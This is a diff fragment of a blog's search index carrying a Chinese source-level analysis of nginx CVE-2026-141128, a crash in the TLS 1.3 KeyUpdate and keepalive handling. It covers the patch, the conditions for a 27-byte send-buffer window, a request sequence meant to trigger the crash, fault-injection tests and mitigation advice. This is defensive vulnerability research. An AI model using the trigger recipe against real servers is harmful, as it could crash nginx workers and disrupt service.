c-&gt;write-&gt;handler;</span><br><span class="line">             c-&gt;write-&gt;handler = ngx_ssl_write_handler;</span><br><span class="line">         &#125;</span><br></pre></td></tr></table></figure>
-<p>第一处改动收紧了恢复条件：只有当  <code>c-&gt;write-&gt;handler</code>  仍然是之前换上去的  <code>ngx_ssl_write_handler</code>  时，才把保存下来的 handler 装回去；如果中途已经有其他模块更换了 handler，就保持不动，仅清空  <code>saved_write_handler</code> 。第二处改动把保存条件从「还没存过」改成「当前 handler 不是替代品」，这样应用改过 handler 之后，下次遇到 WANT_WRITE 依然能重新挂载替代品，避免写事件失联（算是同一提交里顺手修掉的另一个问题）。read 侧的三处改动完全对称，对应 SSL_write () 返回 WANT_READ 的情形。</p>
-<p>搞清楚  <code>saved_write_handler</code>  里存的是什么，整条崩溃路径就明了了。<strong>它存的是进入 WANT_WRITE 之前的那个 handler，即请求阶段的  <code>ngx_http_request_handler</code> </strong>。而  <code>ngx_http_request_handler(ev)</code>  默认  <code>c-&gt;data</code>  指向  <code>ngx_http_request_t</code> ：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">static</span> <span class="keyword">void</span></span><br><span class="line">ngx_http_request_handler(<span class="keyword">ngx_event_t</span> *ev)</span><br><span class="line">&#123;</span><br><span class="line">    <span class="keyword">ngx_connection_t</span>    *c;</span><br><span class="line">    <span class="keyword">ngx_http_request_t</span>  *r;</span><br><span class="line"></span><br><span class="line">    c = ev-&gt;data;</span><br><span class="line">    r = c-&gt;data;                    <span class="comment">/* 这里没有类型标记 */</span></span><br><span class="line"></span><br><span class="line">    ngx_log_debug2(..., <span class="string">&quot;http run request: \&quot;%V?%V\&quot;&quot;</span>, &amp;r-&gt;uri, &amp;r-&gt;args);</span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
-<p>连接转入 keepalive 后， <code>ngx_http_set_keepalive()</code>  会做两件事： <code>wev-&gt;handler = ngx_http_empty_handler</code> ，以及  <code>c-&gt;data = hc</code> （ <code>hc</code>  是  <code>ngx_http_connection_t</code> ，另一种结构体，主要挂着 header 缓冲链表）。指针类型就此错位：旧 handler 仍按  <code>ngx_http_request_t</code>  解释数据，而  <code>c-&gt;data</code>  已经是  <code>ngx_http_connection_t</code> 。后续只要有一次 SSL_read 进入恢复分支，把  <code>ngx_http_request_handler</code>  装回  <code>c-&gt;write-&gt;handler</code>  并执行  <code>ngx_post_event(c-&gt;write)</code> ，事件循环下次调用它时， <code>r-&gt;uri</code> 、 <code>r-&gt;write_event_handler</code>  就会按 request 的偏移去读 hc 的内存，解引用到非法地址后触发段错误。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976805205-39bpl-cve141128_state_3hao.png?v=4" alt="handler 与 c-&gt;data 的错位过程" /></p>
-<h3 id="27-字节的发送缓冲窗口"><a class="anchor" href="#27-字节的发送缓冲窗口">#</a> 27 字节的发送缓冲窗口</h3>
-<p>TLS 1.3 支持在握手结束后随时更新密钥：客户端发来一个 KeyUpdate，服务端收到后需要回复一个 KeyUpdate 应答。这一步在  <code>SSL_read()</code>  内部触发，OpenSSL 需要往发送缓冲写入 27 字节：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">TLSCiphertext 头 5B | inner type 1B | KeyUpdate(24, 0x000001, 0x01) 5B | AEAD tag 16B = 27B</span><br></pre></td></tr></table></figure>
-<p>nginx 侧对应的处理位于 1.30.8 的  <code>src/event/ngx_event_openssl.c</code>  第 2962 行附近：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (sslerr == SSL_ERROR_WANT_WRITE) &#123;</span><br><span class="line"></span><br><span class="line">    ngx_log_debug0(NGX_LOG_DEBUG_EVENT, c-&gt;<span class="built_in">log</span>, <span class="number">0</span>,</span><br><span class="line">                   <span class="string">&quot;SSL_read: want write&quot;</span>);</span><br><span class="line"></span><br><span class="line">    c-&gt;write-&gt;ready = <span class="number">0</span>;</span><br><span class="line">    ...</span><br><span class="line">    <span class="keyword">if</span> (c-&gt;ssl-&gt;saved_write_handler == <span class="literal">NULL</span>) &#123;</span><br><span class="line">        c-&gt;ssl-&gt;saved_write_handler = c-&gt;write-&gt;handler;</span><br><span class="line">        c-&gt;write-&gt;handler = ngx_ssl_write_handler;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> NGX_AGAIN;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p>这里有两个关键细节。第一， <code>ngx_ssl_handle_recv()</code>  在 WANT_WRITE 分支里<strong>不会</strong>恢复 handler（n&gt;0 和 WANT_READ 两个分支都会恢复），因此只要触发了 WANT_WRITE 而请求继续往下走，旧 handler 就会留在  <code>saved_write_handler</code>  里。第二，此时发送缓冲的可用空间有三种情况：大于等于 27 字节时应答正常写出，日志记录  <code>SSL_get_error: 2</code> （WANT_READ）；小于 0 时连 HTTP 响应都发不出去，直接在 SSL_write 阶段被阻塞，日志记录  <code>SSL_get_error: 3</code> ；只有恰好落在 [0, 27) 这 27 字节的区间内，才会出现目标状态  <code>SSL_read: want write</code> 。</p>
-<p>这 27 字节窗口是把公告描述转化成可复现条件后碰到的最窄约束。</p>
-<div class="note warning">
-<p>同一次  <code>SSL_read()</code>  调用里，WANT_WRITE 和「把 body 读完」必须同时发生：读到的字节要足以让 chunked body 收尾，同时 27 字节应答又必须写不进去。缺任何一侧， <code>ngx_ssl_handle_recv()</code>  都会恢复并清空  <code>saved_write_handler</code> ，后面的错位也就不会发生。</p>
-</div>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976809196-t0qks-cve141128_buffer_3hao.png?v=4" alt="发送缓冲账本：wmem 与 Send-Q 差出一倍，27 字节窗口" /></p>
-<h3 id="对比环境与发送缓冲实测"><a class="anchor" href="#对比环境与发送缓冲实测">#</a> 对比环境与发送缓冲实测</h3>
-<p>实验环境跑在 127.0.0.1：8443 端口起 nginx 1.30.8，8444 端口起 1.30.9，配置自签证书、 <code>ssl_protocols TLSv1.3</code>  和  <code>keepalive_timeout 65</code> ，后端挂一个 127.0.0.1:9000 的假上游。客户端用 OpenSSL 3 写了几十行 C，直接调用  <code>SSL_key_update(ssl, SSL_KEY_UPDATE_REQUESTED)</code>  再接  <code>SSL_do_handshake()</code> ，按 TLS 1.3 的标准流程把 KeyUpdate 发出去。</p>
-<p>先确认了一点：握手后发一次 KeyUpdate，80ms 后  <code>ioctl(FIONREAD)</code>  测得 socket 上积压了 542 字节，解析出来是两条 266 字节的 NewSessionTicket 记录；读掉后再发一次 KeyUpdate，这次上来的正好是 <strong>27 字节</strong>，也就是服务端的 KeyUpdate 应答。这证明 27 字节确实是在服务端  <code>SSL_read()</code>  内部直接写出的，而非等到下次 SSL_write 才刷出去。</p>
-<p>为了精确填满发送缓冲，先测出不同配置下的阻塞阈值。默认配置下（客户端  <code>SO_RCVBUF=2048</code> ，服务端不显式设置 sndbuf），将静态响应从 20KB 逐步增加到 8MB，nginx 每次都在 <strong>2,031,356 字节</strong>附近卡住：2031350 可以完整落地，2032000 就会写不完。加上  <code>listen 127.0.0.1:8443 ssl sndbuf=65536;</code>  后，阈值降到 68.9KB 上下；改成  <code>sndbuf=8192</code> ，降到 9.7KB 上下。但用  <code>ss -tmi</code>  观察发现一个差异：服务端 Send-Q 显示 68126， <code>skmem</code>  里的 w 却已经是 125726， <code>tb</code>  为 131072。原因是<strong>内核按 skb truesize 记账</strong>，1KB 的分段每个 skb 实际占掉接近两倍内存，所以按字节算还剩 62KB 空位，按内核记账其实只剩 5KB，能不能写下去并不取决于 payload 的净字节数。</p>
-<h3 id="构造请求结束但写操作挂起的路径"><a class="anchor" href="#构造请求结束但写操作挂起的路径">#</a> 构造 “请求结束但写操作挂起” 的路径</h3>
-<p>反查状态机可以看到， <code>ngx_http_finalize_request(r, NGX_DONE)</code>  分支<strong>不检查</strong>  <code>r-&gt;buffered / c-&gt;buffered</code> ，会直接进入  <code>ngx_http_finalize_connection()</code> 。只要  <code>r-&gt;main-&gt;count == 1</code>  且  <code>r-&gt;keepalive</code>  为真，就会调用  <code>ngx_http_set_keepalive()</code> 。源码里能让连接带着未完成的写操作转入 keepalive 的入口正是这里，而  <code>ngx_http_discarded_request_body_handler()</code>  在丢弃完 body 后就会带着  <code>NGX_DONE</code>  调用它。</p>
-<p>据此设计的触发流程分为两步：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /big-&lt;N&gt;        →  把发送缓冲灌满，最后几十字节留给下面的 404 响应</span><br><span class="line">POST /p&lt;R&gt;（chunked）→  404，命中 error_page 做一次内部重定向，响应先写出去</span><br><span class="line">                        然后才轮到丢弃 body；body 的终止块 5\r\nAAAAA\r\n0\r\n\r\n</span><br><span class="line">                        要和 KeyUpdate 同一批到达，让 ngx_ssl_recv 里第一次 SSL_read</span><br><span class="line">                        拿 15 字节、第二次 SSL_read 正好撞上 KeyUpdate 而 WANT_WRITE</span><br></pre></td></tr></table></figure>
-<p>请求头不能和 body 一起发出，否则 nginx 一次  <code>recv</code>  会把它们同时读进  <code>r-&gt;header_in</code> ，chunked 解析器直接从缓冲里消耗掉那 15 字节（日志里表现为连串  <code>http chunked byte</code> ），根本走不到 SSL_read。需要等 404 响应写完之后，再单独发送 body 和 KeyUpdate。</p>
-<p>测试中还碰到一个容易忽略的限制： <code>keepalive_requests</code> 。在同一连接上循环请求  <code>/p&lt;R&gt;</code>  逐字节扫描响应大小时，前 99 次都正常，从第 100 次起响应头突然变为  <code>Connection: close</code> ，不再进入 keepalive。源码  <code>ngx_http_core_module.c</code>  的  <code>ngx_http_update_location_config()</code>  里写了这一行：</p>
-<figure class="highlight c"><table><tr><td class="code"><pre><span class="line">&#125; <span class="keyword">else</span> <span class="keyword">if</span> (r-&gt;connection-&gt;requests &gt;= clcf-&gt;keepalive_requests) &#123;</span><br><span class="line">    r-&gt;keepalive = <span class="number">0</span>;</span><br></pre></td></tr></table></figure>
-<p>默认配置是  <code>keepalive_requests 100</code> ，到第 100 个请求就会主动关闭 keepalive。扫描前需要把它调大到几千，否则第 100 次之后都是在空跑。</p>
-<h3 id="实测卡在-27-字节窗口"><a class="anchor" href="#实测卡在-27-字节窗口">#</a> 实测卡在 27 字节窗口</h3>
-<p>满足所有前置条件后，日志稳定输出如下内容：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">http read discarded body</span><br><span class="line">SSL_read: 15</span><br><span class="line">SSL_read: -1</span><br><span class="line">SSL_get_error: 2                    ← 应答写下去了，WANT_READ</span><br><span class="line">http chunked byte: 35 0D 0A 41 ...  ← body 解析完</span><br><span class="line">http finalize request: -4, &quot;/e-60?&quot; a:1, c:1</span><br><span class="line">set http keepalive handler</span><br></pre></td></tr></table></figure>
-<p><code>http finalize request: -4</code>  对应的就是 NGX_DONE， <code>a:1</code>  说明 count 已经减到 1，随后进入  <code>set http keepalive handler</code> 。但连接带着已经被清空的  <code>saved_write_handler</code>  进了 keepalive，因为刚才那次 SSL_read 把 27 字节应答成功写出后又收到了 WANT_READ， <code>ngx_ssl_handle_recv()</code>  顺带恢复并清空了它。</p>
-<p>围绕这 27 字节做了大量参数组合测试： <code>big</code>  从 9400 扫到 10600，响应体 R 从 60 扫到 420， <code>SO_RCVBUF</code>  覆盖 1152 到 65536， <code>TCP_WINDOW_CLAMP</code>  覆盖 0 到 1024，搭配默认 / 65536 / 8192 三套 sndbuf，body 和 KeyUpdate 的发送间隔设为 0～10ms。随机跑了 900 组并外加几轮逐字节扫描， <code>SSL_read: want write</code>  依然一次也没有出现。响应写不出去的轮次全都停在  <code>SSL_get_error: 3</code> （SSL_write 阶段就阻塞了）；而响应能写进去的轮次，那 27 字节应答也一并写了进去。</p>
-<p>原因出在粒度上。客户端每次 ACK 会把接收窗口重新拉开（实测约 2KB），内核那侧的可用空间按千字节跳变；而 wmem 记账那侧又按 skb truesize 计费，每次也是几百字节一跳。两边粒度都远大于 27 字节，在无延迟干扰的纯回环环境里很难刚好卡进 [0,27)。真实网络中存在较大的 RTT、小窗口、TCP 重传以及窗口探测，才更容易出现公告所说的「send-buffer-full 与 keepalive 切换同时发生」的状态。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976813162-pbn5c-cve141128_patch_3hao.png?v=4" alt="1.30.9 的恢复检查流程" /></p>
-<h3 id="故障注入验证后半段崩溃"><a class="anchor" href="#故障注入验证后半段崩溃">#</a> 故障注入验证后半段崩溃</h3>
-<p>虽然纯回环环境很难撞进那 27 字节窗口，但后半段的「脏状态触发崩溃」可以单独验证。在测试构建的  <code>ngx_http_set_keepalive()</code>  中加入一行仅用于实验的故障注入：在执行  <code>c-&gt;data = hc</code>  和  <code>wev-&gt;handler = ngx_http_empty_handler</code>  之前，把当时仍为  <code>ngx_http_request_handler</code>  的  <code>c-&gt;write-&gt;handler</code>  写入  <code>c-&gt;ssl-&gt;saved_write_handler</code> ，模拟上一次  <code>SSL_read()</code>  WANT_WRITE 后请求直接进入 keepalive 的状态。客户端完成正常 TLS 1.3 握手并 GET 静态文件、读完响应后，再用 raw socket 在同一连接上发送 1 个字节  <code>0x17</code> （仅包含 TLS 记录头的首字节），使读事件把  <code>SSL_read</code>  推进  <code>SSL_ERROR_WANT_READ</code>  的恢复分支。</p>
-<p>1.30.8 的 debug 级日志里记录了相关函数地址：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">[alert] ... FAULT-INJECT keepalive saved_write_handler=0x55E34A3741C7 wev=0x55E34A3741C7 c=0x55E35634CCB0</span><br><span class="line">[alert] ... FAULT-RESTORE(1.30.8) saved=0x55E34A3741C7 current_wev=0x55E34A37211B c=0x55E35634CCB0 data=0x55E356344360</span><br><span class="line">[alert] ... worker process 410247 exited on signal 11</span><br></pre></td></tr></table></figure>
-<p>用 nm 核对地址后 16 位可以看到： <code>ngx_http_request_handler</code>  位于  <code>0x6a1c7</code> ， <code>ngx_http_empty_handler</code>  位于  <code>0x6811b</code> 。 <code>saved</code>  确实是旧的 request handler，恢复时连接上的 handler 已经切成了 empty handler， <code>c-&gt;data</code> （ <code>0x...4360</code> ）也已指向  <code>ngx_http_connection_t</code> 。切到 notice 级日志再复跑一次拿到 core，gdb 回溯栈顶显示  <code>#0 0x1</code> 、 <code>#1 ngx_http_request_handler (ev=...) at src/http/ngx_http_request.c:2583</code> ，正好对应  <code>r-&gt;write_event_handler(r)</code> 。程序把 keepalive 的  <code>hc</code>  当成  <code>ngx_http_request_t</code>  按偏移取函数指针，最终跳转到  <code>0x1</code> 。</p>
-<p>把相同的注入和触发步骤放到 1.30.9 上： <code>saved</code>  依然是  <code>0x...42C7</code> （ <code>ngx_http_request_handler</code> ），当前  <code>wev</code>  是  <code>0x...221B</code> （ <code>ngx_http_empty_handler</code> ），但日志中打印了  <code>FAULT-RESTORE(1.30.9) ... match=0</code> 。由于  <code>c-&gt;write-&gt;handler == ngx_ssl_write_handler</code>  不成立， <code>saved_write_handler</code>  被直接清零，没有把过期的 handler 装回去， <code>ngx_post_event</code>  调度的仍是  <code>ngx_http_empty_handler</code> ，worker 进程保持正常，未发生 signal 11。</p>
-<p>由此可见，1.30.9 拦住的正是恢复分支里的  <code>if (c-&gt;write-&gt;handler == ngx_ssl_write_handler)</code>  条件。只要 handler 已经被 keepalive 替换成  <code>ngx_http_empty_handler</code> ，陈旧的  <code>ngx_http_request_handler</code>  就再也无法被写回  <code>c-&gt;write-&gt;handler</code> 。前端那 27 字节的  <code>SSL_read: want write</code>  在这次实验里没能触发（900 组随机参数和逐字节扫描结果都是 0），但只要它发生，1.30.8 就会走入上述崩溃路径，而 1.30.9 会在这里截断。</p>
-<h3 id="1309-拦截的具体位置"><a class="anchor" href="#1309-拦截的具体位置">#</a> 1.30.9 拦截的具体位置</h3>
-<p>对 8444 端口的 1.30.9 发送同样请求时，即使 WANT_WRITE 后应用半路更换了 handler（比如换成 keepalive 的 empty_handler），恢复分支也会因为  <code>c-&gt;write-&gt;handler != ngx_ssl_write_handler</code>  而只清空  <code>saved_write_handler</code> ，不恢复  <code>ngx_http_request_handler</code> ， <code>ngx_post_event(c-&gt;write)</code>  也就不会挂上错误的回调。如果 handler 仍然是替代品（没有被应用改写过），恢复逻辑照常执行，不影响原有行为。</p>
-<p>此外，补丁顺带修改了保存条件，其实也暴露了另一个隐蔽问题：旧代码只要应用改过一次 handler， <code>saved_write_handler == NULL</code>  就不再成立，导致替代品无法再次安装，写事件会持续落到其他 handler 上，TLS 层停摆。这虽不会崩溃，但会造成连接级卡死，只是公告里没有展开说明。</p>
-<h3 id="排查与缓解建议"><a class="anchor" href="#排查与缓解建议">#</a> 排查与缓解建议</h3>
-<ul>
-<li>核对版本：1.13.0 到 1.30.8、1.31.0 到 1.31.10 均受影响，1.30.9 和 1.31.11 起已修复。</li>
-<li>禁用 TLS 1.3（ <code>ssl_protocols TLSv1.2;</code> ）可以规避 KeyUpdate 路径，但代价很大，官方也仅将其作为最后手段。</li>
-<li>监控上最直接的信号是 worker 异常重启：关注 master 日志里的  <code>worker process &lt;pid&gt; exited on signal 11</code> ，或者 systemd 下的  <code>nginx.service: worker process exited, code=dumped</code> 。告警规则盯住 worker respawn 频率，比盯着 5xx 更敏感。</li>
-<li><code>keepalive_timeout 0</code>  理论上会让  <code>r-&gt;keepalive</code>  置 0，从而绕开  <code>ngx_http_finalize_connection()</code>  里的  <code>ngx_http_set_keepalive()</code> ，阻断这条路径（这一点未在实验里验证）。但放弃 keepalive 的性能代价远高于升个小版本，不建议用来替代升级。</li>
-</ul>
-<div class="note info">
-<p>想确认实例有没有触发过这个问题，查 master 的 error log 比 access log 有效得多。worker 崩溃会留下  <code>[alert]</code>  级别日志并带  <code>worker process &lt;pid&gt; exited on signal 11</code> ，而访问日志里通常看不到异常，客户端只会遇到连接被重置。</p>
-</div>
-<h3 id="当前复现进度"><a class="anchor" href="#当前复现进度">#</a> 当前复现进度</h3>
-<p>自然路径的前半段尚未在回环环境中触发：900 组随机参数加逐字节扫描， <code>SSL_read: want write</code>  计数一直为 0，所以端到端命中 27 字节窗口这一步仍待验证。不过后半段已经在测试构建里实测确认：通过故障注入把  <code>saved_write_handler</code>  保留进 keepalive，再触发一次  <code>SSL_ERROR_WANT_READ</code> ，1.30.8 会稳定触发 SIGSEGV（core 文件中  <code>ngx_http_request_handler</code>  的  <code>r-&gt;write_event_handler(r)</code>  跳转到  <code>0x1</code> ），1.30.9 则因为  <code>c-&gt;write-&gt;handler == ngx_ssl_write_handler</code>  判断为  <code>match=0</code>  而安全忽略。如果后续想进一步击中前半段，可以尝试三个思路：把 404 的 error_page 文件按 1 字节步进在同一连接里循环测试，减少建连时的窗口波动；用  <code>tc netem</code>  给回环接口加几十毫秒延迟让发送窗口停滞在零；或者把客户端的  <code>TCP_WINDOW_CLAMP</code>  压到 128 字节以下，把窗口变化粒度降到字节级。一旦成功命中，日志里会先出现  <code>SSL_read: want write</code> 。</p>
-]]></content>
-      <categories>
-        <category>计算机科学</category>
-      </categories>
-      <tags>
-        <tag>漏洞分析</tag>
-        <tag>nginx</tag>
-        <tag>TLS 1.3</tag>
-        <tag>CVE-2026-141128</tag>
-        <tag>事件驱动</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>CVE-2026-142748 里的三个 ASP.NET 逻辑缺陷与两层补丁核查</title>
     <url>/2026/12/22/nemesiis-cve-2026-142748-iis-aspnet-rce/</url>
     <content><![CDATA[<h2 id="漏洞背景与影响范围"><a class="anchor" href="#漏洞背景与影响范围">#</a> 漏洞背景与影响范围</h2>
@@ -2787,6 +2708,85 @@
         <tag>CVE-2026-142748</tag>
         <tag>IIS</tag>
         <tag>ASP.NET</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>nginx CVE-2026-141128 源码分析：TLS 1.3 keepalive 指针错位和 27 字节窗口</title>
+    <url>/2026/12/22/nginx-tls13-keepalive-saved-write-handler-cve-2026-141128/</url>
+    <content><![CDATA[<h2 id="问题背景与修复提交"><a class="anchor" href="#问题背景与修复提交">#</a> 问题背景与修复提交</h2>
+<p>12 月 9 日 nginx 发布了 1.30.9（主线 1.31.11），changelog 里六条更新全是安全修复，影响范围最广的是 CVE-2026-141128：只要服务端协商了 TLS 1.3 并开启 keepalive，客户端发送 KeyUpdate 就有机会触发 worker 段错误，随后由 master 重新拉起。F5 公告编号 K000163953，CVSS 4.0 评分 6.9，受影响版本为 1.13.0 到 1.30.8（主线 1.31.0 到 1.31.10），由 Wiz 的 Sagi Tzadik 报告，目前没有公开 PoC。</p>
+<p>公告里的机制描述比较抽象：SSL_read () 需要写数据时恰逢 send buffer 写满，返回 SSL_ERROR_WANT_WRITE，nginx 保存并替换了写 handler；如果这个延迟写尚未完成时请求就结束了，连接转入 HTTP keepalive，c-&gt;data 被换成 keepalive 结构；后续一旦恢复过期的写 handler，它就会按旧结构类型去访问新指针，导致 worker 崩溃。光看文字很难确定具体是哪几行代码、在什么时序下触发的。于是把 1.30.8 和 1.30.9 各编译一份，在同一台机器上做对比测试。</p>
+<a id="more"></a>
+<h3 id="补丁里的六处检查"><a class="anchor" href="#补丁里的六处检查">#</a> 补丁里的六处检查</h3>
+<p>修复提交只改了  <code>src/event/ngx_event_openssl.c</code>  一个文件，增 36 行、删 12 行，核心逻辑就是三处检查，write 侧和 read 侧对称各做一遍。</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"><span class="meta">@@ -2917,7 +2917,10 @@</span></span><br><span class="line">         if (c-&gt;ssl-&gt;saved_write_handler) &#123;</span><br><span class="line"><span class="deletion">-            c-&gt;write-&gt;handler = c-&gt;ssl-&gt;saved_write_handler;</span></span><br><span class="line"><span class="addition">+            if (c-&gt;write-&gt;handler == ngx_ssl_write_handler) &#123;</span></span><br><span class="line"><span class="addition">+                c-&gt;write-&gt;handler = c-&gt;ssl-&gt;saved_write_handler;</span></span><br><span class="line"><span class="addition">+            &#125;</span></span><br><span class="line">             c-&gt;ssl-&gt;saved_write_handler = NULL;</span><br><span class="line">             c-&gt;write-&gt;ready = 1;</span><br><span class="line"></span><br><span class="line"><span class="meta">@@ -2971,7 +2977,7 @@</span></span><br><span class="line"><span class="deletion">-        if (c-&gt;ssl-&gt;saved_write_handler == NULL) &#123;</span></span><br><span class="line"><span class="addition">+        if (c-&gt;write-&gt;handler != ngx_ssl_write_handler) &#123;</span></span><br><span class="line">             c-&gt;ssl-&gt;saved_write_handler = c-&gt;write-&gt;handler;</span><br><span class="line">             c-&gt;write-&gt;handler = ngx_ssl_write_handler;</span><br><span class="line">         &#125;</span><br></pre></td></tr></table></figure>
+<p>第一处改动收紧了恢复条件：只有当  <code>c-&gt;write-&gt;handler</code>  仍然是之前换上去的  <code>ngx_ssl_write_handler</code>  时，才把保存下来的 handler 装回去；如果中途已经有其他模块更换了 handler，就保持不动，仅清空  <code>saved_write_handler</code> 。第二处改动把保存条件从「还没存过」改成「当前 handler 不是替代品」，这样应用改过 handler 之后，下次遇到 WANT_WRITE 依然能重新挂载替代品，避免写事件失联（算是同一提交里顺手修掉的另一个问题）。read 侧的三处改动完全对称，对应 SSL_write () 返回 WANT_READ 的情形。</p>
+<p>搞清楚  <code>saved_write_handler</code>  里存的是什么，整条崩溃路径就明了了。<strong>它存的是进入 WANT_WRITE 之前的那个 handler，即请求阶段的  <code>ngx_http_request_handler</code> </strong>。而  <code>ngx_http_request_handler(ev)</code>  默认  <code>c-&gt;data</code>  指向  <code>ngx_http_request_t</code> ：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">static</span> <span class="keyword">void</span></span><br><span class="line">ngx_http_request_handler(<span class="keyword">ngx_event_t</span> *ev)</span><br><span class="line">&#123;</span><br><span class="line">    <span class="keyword">ngx_connection_t</span>    *c;</span><br><span class="line">    <span class="keyword">ngx_http_request_t</span>  *r;</span><br><span class="line"></span><br><span class="line">    c = ev-&gt;data;</span><br><span class="line">    r = c-&gt;data;                    <span class="comment">/* 这里没有类型标记 */</span></span><br><span class="line"></span><br><span class="line">    ngx_log_debug2(..., <span class="string">&quot;http run request: \&quot;%V?%V\&quot;&quot;</span>, &amp;r-&gt;uri, &amp;r-&gt;args);</span><br><span class="line">    ...</span><br></pre></td></tr></table></figure>
+<p>连接转入 keepalive 后， <code>ngx_http_set_keepalive()</code>  会做两件事： <code>wev-&gt;handler = ngx_http_empty_handler</code> ，以及  <code>c-&gt;data = hc</code> （ <code>hc</code>  是  <code>ngx_http_connection_t</code> ，另一种结构体，主要挂着 header 缓冲链表）。指针类型就此错位：旧 handler 仍按  <code>ngx_http_request_t</code>  解释数据，而  <code>c-&gt;data</code>  已经是  <code>ngx_http_connection_t</code> 。后续只要有一次 SSL_read 进入恢复分支，把  <code>ngx_http_request_handler</code>  装回  <code>c-&gt;write-&gt;handler</code>  并执行  <code>ngx_post_event(c-&gt;write)</code> ，事件循环下次调用它时， <code>r-&gt;uri</code> 、 <code>r-&gt;write_event_handler</code>  就会按 request 的偏移去读 hc 的内存，解引用到非法地址后触发段错误。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976805205-39bpl-cve141128_state_3hao.png?v=4" alt="handler 与 c-&gt;data 的错位过程" /></p>
+<h3 id="27-字节的发送缓冲窗口"><a class="anchor" href="#27-字节的发送缓冲窗口">#</a> 27 字节的发送缓冲窗口</h3>
+<p>TLS 1.3 支持在握手结束后随时更新密钥：客户端发来一个 KeyUpdate，服务端收到后需要回复一个 KeyUpdate 应答。这一步在  <code>SSL_read()</code>  内部触发，OpenSSL 需要往发送缓冲写入 27 字节：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">TLSCiphertext 头 5B | inner type 1B | KeyUpdate(24, 0x000001, 0x01) 5B | AEAD tag 16B = 27B</span><br></pre></td></tr></table></figure>
+<p>nginx 侧对应的处理位于 1.30.8 的  <code>src/event/ngx_event_openssl.c</code>  第 2962 行附近：</p>
+<figure class="highlight c"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (sslerr == SSL_ERROR_WANT_WRITE) &#123;</span><br><span class="line"></span><br><span class="line">    ngx_log_debug0(NGX_LOG_DEBUG_EVENT, c-&gt;<span class="built_in">log</span>, <span class="number">0</span>,</span><br><span class="line">                   <span class="string">&quot;SSL_read: want write&quot;</span>);</span><br><span class="line"></span><br><span class="line">    c-&gt;write-&gt;ready = <span class="number">0</span>;</span><br><span class="line">    ...</span><br><span class="line">    <span class="keyword">if</span> (c-&gt;ssl-&gt;saved_write_handler == <span class="literal">NULL</span>) &#123;</span><br><span class="line">        c-&gt;ssl-&gt;saved_write_handler = c-&gt;write-&gt;handler;</span><br><span class="line">        c-&gt;write-&gt;handler = ngx_ssl_write_handler;</span><br><span class="line">    &#125;</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> NGX_AGAIN;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p>这里有两个关键细节。第一， <code>ngx_ssl_handle_recv()</code>  在 WANT_WRITE 分支里<strong>不会</strong>恢复 handler（n&gt;0 和 WANT_READ 两个分支都会恢复），因此只要触发了 WANT_WRITE 而请求继续往下走，旧 handler 就会留在  <code>saved_write_handler</code>  里。第二，此时发送缓冲的可用空间有三种情况：大于等于 27 字节时应答正常写出，日志记录  <code>SSL_get_error: 2</code> （WANT_READ）；小于 0 时连 HTTP 响应都发不出去，直接在 SSL_write 阶段被阻塞，日志记录  <code>SSL_get_error: 3</code> ；只有恰好落在 [0, 27) 这 27 字节的区间内，才会出现目标状态  <code>SSL_read: want write</code> 。</p>
+<p>这 27 字节窗口是把公告描述转化成可复现条件后碰到的最窄约束。</p>
+<div class="note warning">
+<p>同一次  <code>SSL_read()</code>  调用里，WANT_WRITE 和「把 body 读完」必须同时发生：读到的字节要足以让 chunked body 收尾，同时 27 字节应答又必须写不进去。缺任何一侧， <code>ngx_ssl_handle_recv()</code>  都会恢复并清空  <code>saved_write_handler</code> ，后面的错位也就不会发生。</p>
+</div>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1797976809196-t0qks-cve141128_buffer_3hao.png?v=4" alt="发送缓冲账本：wmem 与 Send-Q 差出一倍，27 字节窗口" /></p>
+<h3 id="对比环境与发送缓冲实测"><a class="anchor" href="#对比环境与发送缓冲实测">#</a> 对比环境与发送缓冲实测</h3>
+<p>实验环境跑在 127.0.0.1：8443 端口起 nginx 1.30.8，8444 端口起 1.30.9，配置自签证书、 <code>ssl_protocols TLSv1.3</code>  和  <code>keepalive_timeout 65</code> ，后端挂一个 127.0.0.1:9000 的假上游。客户端用 OpenSSL 3 写了几十行 C，直接调用  <code>SSL_key_update(ssl, SSL_KEY_UPDATE_REQUESTED)</code>  再接  <code>SSL_do_handshake()</code> ，按 TLS 1.3 的标准流程把 KeyUpdate 发出去。</p>
+<p>先确认了一点：握手后发一次 KeyUpdate，80ms 后  <code>ioctl(FIONREAD)</code>  测得 socket 上积压了 542 字节，解析出来是两条 266 字节的 NewSessionTicket 记录；读掉后再发一次 KeyUpdate，这次上来的正好是 <strong>27 字节</strong>，也就是服务端的 KeyUpdate 应答。这证明 27 字节确实是在服务端  <code>SSL_read()</code>  内部直接写出的，而非等到下次 SSL_write 才刷出去。</p>
